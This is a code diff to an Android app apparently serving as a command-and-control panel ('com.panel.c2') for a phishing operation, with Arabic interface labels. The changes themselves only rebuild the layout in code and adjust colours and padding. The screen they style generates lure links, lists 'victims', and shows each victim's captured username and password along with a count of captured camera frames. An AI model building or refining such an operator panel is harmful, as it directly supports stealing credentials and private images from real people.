@@ -3,12 +3,16 @@ package com.panel.c2;
 import android.Manifest;
 import android.content.Intent;
 import android.content.pm.PackageManager;
+import android.graphics.Color;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.view.Gravity;
+import android.view.ViewGroup;
 import android.widget.Button;
 import android.widget.LinearLayout;
+import android.widget.ScrollView;
 import android.widget.TextView;
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.app.ActivityCompat;
@@ -32,13 +36,43 @@ public class MainActivity extends AppCompatActivity {
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
-        setContentView(R.layout.activity_main);
 
-        linkView = findViewById(R.id.linkView);
-        listView = findViewById(R.id.listView);
+        LinearLayout root = new LinearLayout(this);
+        root.setOrientation(LinearLayout.VERTICAL);
+        root.setBackgroundColor(Color.parseColor("#0D0D0F"));
+        root.setPadding(32, 32, 32, 32);
 
-        findViewById(R.id.newLinkBtn).setOnClickListener(v -> generateLink());
-        findViewById(R.id.refreshBtn).setOnClickListener(v -> loadVictims());
+        Button newLink = new Button(this);
+        newLink.setText("رابط جديد");
+        newLink.setBackgroundColor(Color.parseColor("#0A84FF"));
+        newLink.setTextColor(Color.WHITE);
+        newLink.setOnClickListener(v -> generateLink());
+        root.addView(newLink);
+
+        linkView = new TextView(this);
+        linkView.setTextColor(Color.WHITE);
+        linkView.setTextSize(14);
+        linkView.setPadding(0, 24, 0, 24);
+        linkView.setTextIsSelectable(true);
+        root.addView(linkView);
+
+        Button refresh = new Button(this);
+        refresh.setText("تحديث");
+        refresh.setBackgroundColor(Color.parseColor("#34C759"));
+        refresh.setTextColor(Color.WHITE);
+        refresh.setOnClickListener(v -> loadVictims());
+        root.addView(refresh);
+
+        ScrollView scroll = new ScrollView(this);
+        scroll.setLayoutParams(new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.MATCH_PARENT));
+        listView = new LinearLayout(this);
+        listView.setOrientation(LinearLayout.VERTICAL);
+        scroll.addView(listView);
+        root.addView(scroll);
+
+        setContentView(root);
 
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             if (ContextCompat.checkSelfPermission(this,
@@ -83,7 +117,7 @@ public class MainActivity extends AppCompatActivity {
                     listView.removeAllViews();
                     TextView t = new TextView(this);
                     t.setText("خطأ: " + e.getMessage());
-                    t.setTextColor(0xFFFF4444);
+                    t.setTextColor(Color.parseColor("#FF4444"));
                     listView.addView(t);
                 });
             }
@@ -101,18 +135,18 @@ public class MainActivity extends AppCompatActivity {
 
                 LinearLayout card = new LinearLayout(this);
                 card.setOrientation(LinearLayout.VERTICAL);
-                card.setPadding(24, 24, 24, 24);
-                card.setBackgroundColor(0xFF1C1C1E);
+                card.setPadding(48, 48, 48, 48);
+                card.setBackgroundColor(Color.parseColor("#1C1C1E"));
 
                 LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
-                        LinearLayout.LayoutParams.MATCH_PARENT,
-                        LinearLayout.LayoutParams.WRAP_CONTENT);
-                lp.setMargins(0, 0, 0, 16);
+                        ViewGroup.LayoutParams.MATCH_PARENT,
+                        ViewGroup.LayoutParams.WRAP_CONTENT);
+                lp.setMargins(0, 0, 0, 32);
                 card.setLayoutParams(lp);
 
                 TextView title = new TextView(this);
                 title.setText("ID: " + id + "\nبيانات: " + creds + " | صور: " + frames);
-                title.setTextColor(0xFFFFFFFF);
+                title.setTextColor(Color.WHITE);
                 title.setTextSize(15);
                 card.addView(title);
 
@@ -120,16 +154,16 @@ public class MainActivity extends AppCompatActivity {
                     TextView c = new TextView(this);
                     JSONObject lc = v.getJSONObject("lastCred");
                     c.setText("👤 " + lc.optString("u", "-") + "  🔑 " + lc.optString("p", "-"));
-                    c.setTextColor(0xFFFFAA00);
+                    c.setTextColor(Color.parseColor("#FFAA00"));
                     c.setTextSize(13);
-                    c.setPadding(0, 8, 0, 0);
+                    c.setPadding(0, 16, 0, 0);
                     card.addView(c);
                 }
 
                 Button open = new Button(this);
                 open.setText("عرض الضحايا");
-                open.setBackgroundColor(0xFF0A84FF);
-                open.setTextColor(0xFFFFFFFF);
+                open.setBackgroundColor(Color.parseColor("#0A84FF"));
+                open.setTextColor(Color.WHITE);
                 open.setOnClickListener(x -> {
                     Intent i2 = new Intent(MainActivity.this, VictimActivity.class);
                     i2.putExtra("id", id);
